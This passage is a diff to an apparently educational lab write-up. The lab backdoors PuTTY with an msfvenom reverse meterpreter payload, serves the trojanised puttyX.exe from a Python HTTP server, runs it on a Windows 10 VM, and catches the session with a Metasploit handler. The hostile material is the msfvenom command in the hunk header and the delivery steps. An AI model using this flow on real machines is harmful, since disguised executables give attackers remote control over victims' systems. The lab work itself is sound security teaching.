@@ -331,10 +331,13 @@ sudo msfvenom -a x86 --platform windows -x putty.exe -k -p windows/meterpreter/r
 ***
 
 
-4. Set up your Metasploit listener to receive the connection. The practical flow is:
-* Listener running in its own tab (handler waiting)
-* HTTP server running in its own tab (serving /var/www)
-* Then over on [Windows 10 VM], download puttyX.exe and run it
+4. Set up your Metasploit listener to receive the connection.
+
+| The Practical Flow is: |
+| :---- |
+| 1. Listener running in its own tab (handler waiting) 
+| 2. HTTP server running in its own tab (serving /var/www)
+| 3. Then over on [Windows 10 VM], download `puttyX.exe` and run it 
 
 * Since we have selected a `reverse meterpreter` payload, we need to setup the exploit handler to handle the connection back to our attacking (Kali) machine:
 ```
@@ -347,6 +350,39 @@ exploit
 ```
 
 * Output Screenshot:
+<img width="731" height="380" alt="image" src="https://github.com/user-attachments/assets/f1b0c2bb-ceb0-473a-a576-1e139a6ab50d" />
+
+
+
+* Get HTTP Server to run in a fresh terminal via the `/var/www` path:
+```
+python3 -m http.server 8000
+```
+
+* Output Screenshot:
+<img width="756" height="597" alt="image" src="https://github.com/user-attachments/assets/d15c7c27-b73c-40a7-be54-7e267f3b93cf" />
+
+
+* In Windows VM browser type:
+```
+(http://10.0.17.25:8000/puttyX.exe)
+```
+
+* Output Screenshot if the server wasn't started via `/var/www`:
+<img width="1036" height="451" alt="image" src="https://github.com/user-attachments/assets/f90934fc-4475-4845-8937-b571234178b5" />
+
+
+#### Correct Output:
+<img width="954" height="223" alt="image" src="https://github.com/user-attachments/assets/16d58956-0679-4ebc-bd49-35dc55c92689" />
+
+* On Windows Download and Start the _special_ version of `Putty`:
+<img width="570" height="422" alt="image" src="https://github.com/user-attachments/assets/255d3030-eee2-4da1-abd8-832c3ade0b30" />
+<img width="552" height="536" alt="image" src="https://github.com/user-attachments/assets/0a0b231f-4305-4e84-b929-4e3ff82ecbb9" />
+
+* Back on Kali, ensure the session is opened:
+<img width="764" height="450" alt="image" src="https://github.com/user-attachments/assets/42c33dc3-57c5-46c9-a6a7-9c3ea38c9fc2" />
+
+
 
 
 
